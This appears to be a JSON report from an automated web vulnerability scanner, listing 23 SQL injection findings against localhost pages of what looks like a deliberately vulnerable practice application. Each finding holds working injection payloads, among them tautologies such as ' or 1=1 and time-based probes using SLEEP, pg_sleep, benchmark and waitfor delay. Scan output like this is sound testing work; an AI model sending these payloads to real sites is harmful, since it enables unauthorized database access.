@@ -1,0 +1,367 @@
+{
+  "generated_at": "2026-02-16T13:26:05.689534+00:00",
+  "summary": {
+    "findings_count": 23
+  },
+  "findings": [
+    {
+      "type": "sqli_potential",
+      "url": "http://localhost:3000/sqli_2.php",
+      "method": "GET",
+      "param": "movie",
+      "payload": "1 or pg_sleep(__TIME__)--",
+      "indicator": "error:",
+      "status_code": 200,
+      "count": 726,
+      "payload_samples": [
+        "1 or pg_sleep(__TIME__)--",
+        "0x730065006c0065006300740020004000400076006500 ...",
+        "1 or sleep(__TIME__)#"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/sqli_2.php",
+      "method": "GET",
+      "param": null,
+      "payload": "TRUE: AND (1=1)--  | FALSE: AND (1=2)-- ",
+      "indicator": "blind_sql_boolean",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "TRUE: AND (1=1)--  | FALSE: AND (1=2)-- ",
+        "TRUE: AND (2>1)--  | FALSE: AND (2>3)-- "
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/sqli_2.php",
+      "method": "GET",
+      "param": null,
+      "payload": "1 or benchmark(10000000,MD5(1))#",
+      "indicator": "blind_sql_timing",
+      "status_code": 200,
+      "count": 9,
+      "payload_samples": [
+        "1 or benchmark(10000000,MD5(1))#",
+        "1 or sleep(1)#",
+        "benchmark(10000000,MD5(1))#"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "sqli_inj",
+      "url": "http://localhost:3000/xmli_1.php",
+      "method": "GET",
+      "param": "password",
+      "payload": "1 waitfor delay '0:0:10'--",
+      "indicator": "detected_sql_content",
+      "status_code": 200,
+      "count": 249,
+      "payload_samples": [
+        "1 waitfor delay '0:0:10'--",
+        "\"));waitfor delay '0:0:__TIME__'--",
+        "\";waitfor delay '0:0:__TIME__'--"
+      ],
+      "response_snippet": "<br />\n<b>Warning</b>:  SimpleXMLElement::xpath(): Invalid predicate in <b>/app/xmli_1.php</b> on line <b>78</b><br />\n<br />\n<b>Warning</b>:  SimpleXMLElement::xpath(): xmlXPathEval: evaluation faile"
+    },
+    {
+      "type": "sqli_potential",
+      "url": "http://localhost:3000/sqli_1.php",
+      "method": "GET",
+      "param": "title",
+      "payload": "1 waitfor delay '0:0:10'--",
+      "indicator": "you have an error in your sql syntax",
+      "status_code": 200,
+      "count": 237,
+      "payload_samples": [
+        "1 waitfor delay '0:0:10'--",
+        "\"));waitfor delay '0:0:__TIME__'--",
+        "\");waitfor delay '0:0:__TIME__'--"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "sqli_inj",
+      "url": "http://localhost:3000/sqli_1.php",
+      "method": "GET",
+      "param": "title",
+      "payload": "' or 0=0 #",
+      "indicator": "detected_sql_content",
+      "status_code": 200,
+      "count": 15,
+      "payload_samples": [
+        "' or 0=0 #",
+        "' or 1 --'",
+        "' or 1=1 or ''='"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/sqli_1.php",
+      "method": "GET",
+      "param": null,
+      "payload": "TRUE:' or 2>1;# | FALSE:' or 2>3;#",
+      "indicator": "blind_sql_boolean",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "TRUE:' or 2>1;# | FALSE:' or 2>3;#",
+        "TRUE:' or 1=1;# | FALSE:' or 1=2;#"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/sqli_1.php",
+      "method": "GET",
+      "param": null,
+      "payload": "\"' OR SLEEP(1)-- \"",
+      "indicator": "blind_sql_timing",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "\"' OR SLEEP(1)-- \"",
+        "\"%' OR SLEEP(1)-- \""
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/sqli_7.php",
+      "method": "POST",
+      "param": null,
+      "payload": "TRUE:' AND (2>1)--  | FALSE:' AND (2>3)-- ",
+      "indicator": "blind_sql_boolean",
+      "status_code": 200,
+      "count": 36,
+      "payload_samples": [
+        "TRUE:' AND (2>1)--  | FALSE:' AND (2>3)-- ",
+        "TRUE:) AND (1=1)--  | FALSE:) AND (1=2)-- ",
+        "TRUE:) AND (2>1)--  | FALSE:) AND (2>3)-- "
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "sqli_potential",
+      "url": "http://localhost:3000/sqli_13.php",
+      "method": "POST",
+      "param": "movie",
+      "payload": "0x77616974666F722064656C61792027303A303A313027 ...",
+      "indicator": "you have an error in your sql syntax",
+      "status_code": 200,
+      "count": 726,
+      "payload_samples": [
+        "0x77616974666F722064656C61792027303A303A313027 ...",
+        "0x730065006c0065006300740020004000400076006500 ...",
+        "1 or sleep(__TIME__)#"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/sqli_13.php",
+      "method": "POST",
+      "param": null,
+      "payload": "TRUE: AND (2>1)--  | FALSE: AND (2>3)-- ",
+      "indicator": "blind_sql_boolean",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "TRUE: AND (2>1)--  | FALSE: AND (2>3)-- ",
+        "TRUE: AND (1=1)--  | FALSE: AND (1=2)-- "
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/sqli_13.php",
+      "method": "POST",
+      "param": null,
+      "payload": "1 or benchmark(10000000,MD5(1))#",
+      "indicator": "blind_sql_timing",
+      "status_code": 200,
+      "count": 9,
+      "payload_samples": [
+        "1 or benchmark(10000000,MD5(1))#",
+        "1 or sleep(1)#",
+        "benchmark(10000000,MD5(1))#"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "sqli_potential",
+      "url": "http://localhost:3000/sqli_6.php",
+      "method": "POST",
+      "param": "title",
+      "payload": "1 waitfor delay '0:0:10'--",
+      "indicator": "you have an error in your sql syntax",
+      "status_code": 200,
+      "count": 237,
+      "payload_samples": [
+        "1 waitfor delay '0:0:10'--",
+        "\"));waitfor delay '0:0:__TIME__'--",
+        "\");waitfor delay '0:0:__TIME__'--"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "sqli_inj",
+      "url": "http://localhost:3000/sqli_6.php",
+      "method": "POST",
+      "param": "title",
+      "payload": "' or 1=1 or ''='",
+      "indicator": "detected_sql_content",
+      "status_code": 200,
+      "count": 15,
+      "payload_samples": [
+        "' or 1=1 or ''='",
+        "' or 0=0 #",
+        "' or 1 --'"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/sqli_6.php",
+      "method": "POST",
+      "param": null,
+      "payload": "TRUE:' or 2>1;# | FALSE:' or 2>3;#",
+      "indicator": "blind_sql_boolean",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "TRUE:' or 2>1;# | FALSE:' or 2>3;#",
+        "TRUE:' or 1=1;# | FALSE:' or 1=2;#"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/sqli_6.php",
+      "method": "POST",
+      "param": null,
+      "payload": "\"' OR SLEEP(1)-- \"",
+      "indicator": "blind_sql_timing",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "\"' OR SLEEP(1)-- \"",
+        "\"%' OR SLEEP(1)-- \""
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "sqli_inj",
+      "url": "http://localhost:3000/xmli_2.php",
+      "method": "GET",
+      "param": "genre",
+      "payload": "\"));waitfor delay '0:0:__TIME__'--",
+      "indicator": "detected_sql_content",
+      "status_code": 200,
+      "count": 234,
+      "payload_samples": [
+        "\"));waitfor delay '0:0:__TIME__'--",
+        "1 waitfor delay '0:0:10'--",
+        "\");waitfor delay '0:0:__TIME__'--"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "sqli_inj",
+      "url": "http://localhost:3000/xss_href-2.php",
+      "method": "GET",
+      "param": "name",
+      "payload": "1 waitfor delay '0:0:10'--",
+      "indicator": "detected_sql_content",
+      "status_code": 200,
+      "count": 111,
+      "payload_samples": [
+        "1 waitfor delay '0:0:10'--",
+        "\"));waitfor delay '0:0:__TIME__'--",
+        "\");waitfor delay '0:0:__TIME__'--"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/sqli_15.php",
+      "method": "GET",
+      "param": null,
+      "payload": "\"' OR SLEEP(1)-- \"",
+      "indicator": "blind_sql_timing",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "\"' OR SLEEP(1)-- \"",
+        "\"%' OR SLEEP(1)-- \""
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "sqli_potential",
+      "url": "http://localhost:3000/sqli_4.php",
+      "method": "GET",
+      "param": "title",
+      "payload": "1 waitfor delay '0:0:10'--",
+      "indicator": "incorrect syntax",
+      "status_code": 200,
+      "count": 237,
+      "payload_samples": [
+        "1 waitfor delay '0:0:10'--",
+        "\");waitfor delay '0:0:__TIME__'--",
+        "\"));waitfor delay '0:0:__TIME__'--"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/sqli_4.php",
+      "method": "GET",
+      "param": null,
+      "payload": "TRUE:' or 2>1;# | FALSE:' or 2>3;#",
+      "indicator": "blind_sql_boolean",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "TRUE:' or 2>1;# | FALSE:' or 2>3;#",
+        "TRUE:' or 1=1;# | FALSE:' or 1=2;#"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/sqli_4.php",
+      "method": "GET",
+      "param": null,
+      "payload": "\"' OR SLEEP(1)-- \"",
+      "indicator": "blind_sql_timing",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "\"' OR SLEEP(1)-- \"",
+        "\"%' OR SLEEP(1)-- \""
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "sqli_inj",
+      "url": "http://localhost:3000/sqli_13-ps.php",
+      "method": "POST",
+      "param": "movie",
+      "payload": "0 or 1=1",
+      "indicator": "detected_sql_content",
+      "status_code": 302,
+      "count": 789,
+      "payload_samples": [
+        "0 or 1=1",
+        "0x730065006c0065006300740020004000400076006500 ...",
+        "0x77616974666F722064656C61792027303A303A313027 ..."
+      ],
+      "response_snippet": ""
+    }
+  ]
+}
